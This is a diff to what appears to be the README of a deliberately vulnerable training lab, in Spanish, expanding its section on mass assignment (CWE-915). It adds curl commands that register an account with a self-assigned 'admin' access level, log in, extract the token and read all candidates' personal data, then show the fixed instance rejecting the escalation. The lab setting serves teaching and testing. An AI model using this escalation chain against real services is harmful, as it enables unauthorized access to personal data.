@@ -87,11 +87,20 @@ curl -s -X POST http://127.0.0.1:4001/api/cv/import -H 'Content-Type: applicatio
 ```
 
 ### V05 · Mass assignment (CWE-915)
+El registro acepta un `password` opcional para crear cuenta de candidato. Con asignación masiva
+el atacante se auto-asigna `access_level:"admin"`, y la zona `/api/admin/*` (que lee ese campo en
+la BD) se vuelve accesible: escalada real. El PoC `poc/v05-mass-assignment.sh` prueba la cadena
+completa. Resumen manual:
 ```bash
+# Vulnerable: registrarse como admin y usar la zona de administración
 curl -s -X POST http://127.0.0.1:4000/api/candidates -H 'Content-Type: application/json' \
-  -d '{"name":"Mallory","access_level":"admin"}'   # -> access_level:"admin"
+  -d '{"name":"Mallory","email":"m@evil.test","password":"Clave-Lab-123","access_level":"admin"}'  # -> "admin"
+TOK=$(curl -s -X POST http://127.0.0.1:4000/api/auth/candidate-login -H 'Content-Type: application/json' \
+  -d '{"email":"m@evil.test","password":"Clave-Lab-123"}' | sed -n 's/.*"token":"\([^"]*\)".*/\1/p')
+curl -s http://127.0.0.1:4000/api/admin/candidates -H "Authorization: Bearer $TOK"  # -> 200 + PII de todos
+# Fixed: el mismo registro queda como candidate y /admin responde 403
 curl -s -X POST http://127.0.0.1:4001/api/candidates -H 'Content-Type: application/json' \
-  -d '{"name":"Mallory","access_level":"admin"}'   # -> access_level:"candidate"
+  -d '{"name":"Mallory","email":"m@evil.test","password":"Clave-Lab-123","access_level":"admin"}'  # -> "candidate"
 ```
 
 ### V06 · Path traversal (CWE-22)
